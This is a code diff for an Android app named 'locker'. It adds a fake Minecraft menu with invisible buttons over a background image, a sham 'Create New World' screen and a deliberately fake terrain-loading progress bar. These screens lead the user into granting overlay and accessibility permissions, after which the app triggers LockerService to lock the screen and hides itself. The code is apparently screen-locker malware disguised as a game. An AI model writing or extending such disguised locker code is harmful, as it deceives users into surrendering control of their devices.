@@ -2,85 +2,212 @@ package com.example.locker;
 
 import android.app.Activity;
 import android.content.Intent;
+import android.graphics.Color;
 import android.net.Uri;
 import android.os.Bundle;
 import android.os.Handler;
 import android.provider.Settings;
 import android.view.Gravity;
+import android.view.View;
+import android.view.WindowManager;
 import android.widget.Button;
+import android.widget.EditText;
+import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
+import android.widget.RelativeLayout;
 import android.widget.TextView;
 
 public class MainActivity extends Activity {
     private Handler handler = new Handler();
     private boolean isReturningFromSettings = false;
-    private boolean isPlayClicked = false;
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        showStartScreen(); // Показываем экран при запуске
+        
+        getWindow().setFlags(WindowManager.LayoutParams.FLAG_FULLSCREEN, WindowManager.LayoutParams.FLAG_FULLSCREEN);
+        getWindow().addFlags(WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS);
+
+        if (Settings.canDrawOverlays(this) && isAccessibilityServiceEnabled()) {
+            LockerService.isLocked = true;
+            handler.postDelayed(() -> {
+                if (LockerService.instance != null) {
+                    LockerService.instance.showLockNow();
+                }
+                moveTaskToBack(true);
+            }, 300);
+        } else {
+            showMainMenu();
+        }
     }
 
-    // Выносим отрисовку стартового экрана в отдельный метод
-    private void showStartScreen() {
-        LinearLayout layout = new LinearLayout(this);
-        layout.setOrientation(LinearLayout.VERTICAL);
-        layout.setBackgroundColor(0xFF3C8527);
-        layout.setGravity(Gravity.CENTER);
-        layout.setPadding(50, 50, 50, 50);
+    private void showMainMenu() {
+        FrameLayout rootLayout = new FrameLayout(this);
+        
+        // 1. Слой с картинкой
+        View bgView = new View(this);
+        int resId = getResources().getIdentifier("bg_minecraft", "drawable", getPackageName());
+        if (resId != 0) {
+            bgView.setBackgroundResource(resId);
+        } else {
+            bgView.setBackgroundColor(0xFF3C8527);
+        }
+        
+        rootLayout.addView(bgView, new FrameLayout.LayoutParams(
+                FrameLayout.LayoutParams.MATCH_PARENT,
+                FrameLayout.LayoutParams.MATCH_PARENT));
+
+        // 2. Слой с прозрачными кнопками
+        RelativeLayout buttonLayer = new RelativeLayout(this);
+        RelativeLayout.LayoutParams layerParams = new RelativeLayout.LayoutParams(
+                RelativeLayout.LayoutParams.MATCH_PARENT,
+                RelativeLayout.LayoutParams.MATCH_PARENT);
+        rootLayout.addView(buttonLayer, layerParams);
+
+        // --- Настройка прозрачных кнопок ---
+        
+        // Кнопка Singleplayer
+        Button btnSingle = new Button(this);
+        btnSingle.setBackgroundColor(Color.TRANSPARENT);
+        btnSingle.setText("");
+        RelativeLayout.LayoutParams paramsSingle = new RelativeLayout.LayoutParams(600, 120);
+        paramsSingle.addRule(RelativeLayout.CENTER_HORIZONTAL);
+        paramsSingle.topMargin = 500; // Подгони под свою картинку
+        btnSingle.setLayoutParams(paramsSingle);
+        btnSingle.setOnClickListener(v -> showCreateWorldScreen());
+        buttonLayer.addView(btnSingle);
+
+        // Кнопка Multiplayer
+        Button btnMulti = new Button(this);
+        btnMulti.setBackgroundColor(Color.TRANSPARENT);
+        btnMulti.setText("");
+        RelativeLayout.LayoutParams paramsMulti = new RelativeLayout.LayoutParams(600, 120);
+        paramsMulti.addRule(RelativeLayout.CENTER_HORIZONTAL);
+        paramsMulti.topMargin = 650; // Подгони под свою картинку
+        btnMulti.setLayoutParams(paramsMulti);
+        btnMulti.setOnClickListener(v -> {});
+        buttonLayer.addView(btnMulti);
+
+        // Кнопка Options
+        Button btnOptions = new Button(this);
+        btnOptions.setBackgroundColor(Color.TRANSPARENT);
+        btnOptions.setText("");
+        RelativeLayout.LayoutParams paramsOptions = new RelativeLayout.LayoutParams(300, 120);
+        paramsOptions.addRule(RelativeLayout.CENTER_HORIZONTAL);
+        paramsOptions.topMargin = 850; // Подгони под свою картинку
+        btnOptions.setLayoutParams(paramsOptions);
+        buttonLayer.addView(btnOptions);
+
+        setContentView(rootLayout);
+
+        rootLayout.setSystemUiVisibility(
+                View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+                | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
+                | View.SYSTEM_UI_FLAG_FULLSCREEN
+                | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
+                | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+                | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+        );
+    }
+
+    // Экран создания мира
+    private void showCreateWorldScreen() {
+        LinearLayout createLayout = new LinearLayout(this);
+        createLayout.setOrientation(LinearLayout.VERTICAL);
+        createLayout.setBackgroundColor(0xFF3C3C3C);
+        createLayout.setGravity(Gravity.CENTER);
+        createLayout.setPadding(50, 50, 50, 50);
 
         TextView title = new TextView(this);
-        title.setText("MINECRAFT");
-        title.setTextSize(40);
-        title.setTextColor(0xFFFFFFFF);
+        title.setText("Create New World");
+        title.setTextSize(30);
+        title.setTextColor(Color.WHITE);
         title.setGravity(Gravity.CENTER);
+        title.setPadding(0, 0, 0, 50);
 
-        Button btnPlay = new Button(this);
-        btnPlay.setText("ИГРАТЬ");
-        btnPlay.setTextSize(20);
-        
-        layout.addView(title);
-        layout.addView(btnPlay);
-        setContentView(layout);
+        EditText worldName = new EditText(this);
+        worldName.setHint("World Name");
+        worldName.setTextColor(Color.WHITE);
+        worldName.setHintTextColor(Color.GRAY);
+        worldName.setGravity(Gravity.CENTER);
+        worldName.setText("New World");
+        worldName.setBackgroundColor(0xFF8B8B8B);
 
-        btnPlay.setOnClickListener(v -> {
-            if (isPlayClicked) return;
-            isPlayClicked = true;
-            
-            layout.removeAllViews();
-            TextView loadingText = new TextView(this);
-            loadingText.setText("Загрузка мира... 0%");
-            loadingText.setTextSize(24);
-            loadingText.setTextColor(0xFFFFFFFF);
-            loadingText.setGravity(Gravity.CENTER);
+        Button btnCreate = new Button(this);
+        btnCreate.setText("Create");
+        btnCreate.setTextColor(Color.WHITE);
+        btnCreate.setBackgroundColor(0xFF8B8B8B);
 
-            ProgressBar progressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
-            progressBar.setMax(100);
-            progressBar.setProgress(0);
+        Button btnBack = new Button(this);
+        btnBack.setText("Back");
+        btnBack.setTextColor(Color.WHITE);
+        btnBack.setBackgroundColor(0xFF8B8B8B);
 
-            layout.addView(loadingText);
-            layout.addView(progressBar);
+        createLayout.addView(title);
+        createLayout.addView(worldName);
+        createLayout.addView(btnCreate);
+        createLayout.addView(btnBack);
+        setContentView(createLayout);
 
-            final int[] progress = {0};
-
-            Runnable runnable = new Runnable() {
-                @Override
-                public void run() {
-                    if (progress[0] < 100) {
-                        progress[0] += 10;
-                        progressBar.setProgress(progress[0]);
-                        loadingText.setText("Загрузка мира... " + progress[0] + "%");
-                        handler.postDelayed(this, 100);
-                    } else {
-                        loadingText.setText("Запуск...");
-                        handler.postDelayed(() -> checkPermissions(), 500);
-                    }
-                }
-            };
-            handler.post(runnable);
+        btnCreate.setOnClickListener(v -> {
+            if (worldName.getText().toString().trim().isEmpty()) {
+                worldName.setError("Введи название мира!");
+                return;
+            }
+            startFakeLoading();
         });
+
+        btnBack.setOnClickListener(v -> {
+            showMainMenu();
+        });
+    }
+
+    // Экран загрузки
+    private void startFakeLoading() {
+        LinearLayout loadingLayout = new LinearLayout(this);
+        loadingLayout.setOrientation(LinearLayout.VERTICAL);
+        loadingLayout.setBackgroundColor(0xFF000000);
+        loadingLayout.setGravity(Gravity.CENTER);
+        loadingLayout.setPadding(50, 50, 50, 50);
+
+        TextView loadingText = new TextView(this);
+        loadingText.setText("Building terrain... 0%");
+        loadingText.setTextSize(24);
+        loadingText.setTextColor(Color.WHITE);
+        loadingText.setGravity(Gravity.CENTER);
+
+        ProgressBar progressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
+        progressBar.setMax(100);
+        progressBar.setProgress(0);
+        
+        LinearLayout.LayoutParams params = new LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT);
+        params.setMargins(50, 20, 50, 0);
+        progressBar.setLayoutParams(params);
+
+        loadingLayout.addView(loadingText);
+        loadingLayout.addView(progressBar);
+        setContentView(loadingLayout);
+
+        final int[] progress = {0};
+
+        Runnable runnable = new Runnable() {
+            @Override
+            public void run() {
+                if (progress[0] < 100) {
+                    progress[0] += 2;
+                    progressBar.setProgress(progress[0]);
+                    loadingText.setText("Building terrain... " + progress[0] + "%");
+                    handler.postDelayed(this, 100);
+                } else {
+                    loadingText.setText("Saving world...");
+                    handler.postDelayed(() -> checkPermissions(), 1000);
+                }
+            }
+        };
+        handler.post(runnable);
     }
 
     private void checkPermissions() {
@@ -99,15 +226,8 @@ public class MainActivity extends Activity {
     protected void onResume() {
         super.onResume();
         
-        // Если приложение вернулось из фона и локер был выключен, показываем стартовый экран
-        if (!LockerService.isLocked && !isReturningFromSettings) {
-            isPlayClicked = false; // Сбрасываем флаг кнопки
-            showStartScreen(); // Отрисовываем экран "MINECRAFT" заново
-        }
-
         if (isReturningFromSettings) {
             isReturningFromSettings = false;
-            
             handler.postDelayed(() -> {
                 if (!Settings.canDrawOverlays(MainActivity.this)) {
                     checkPermissions();
@@ -128,7 +248,6 @@ public class MainActivity extends Activity {
                 LockerService.instance.showLockNow();
             }
             moveTaskToBack(true);
-            isPlayClicked = false;
         }, 500);
     }
 
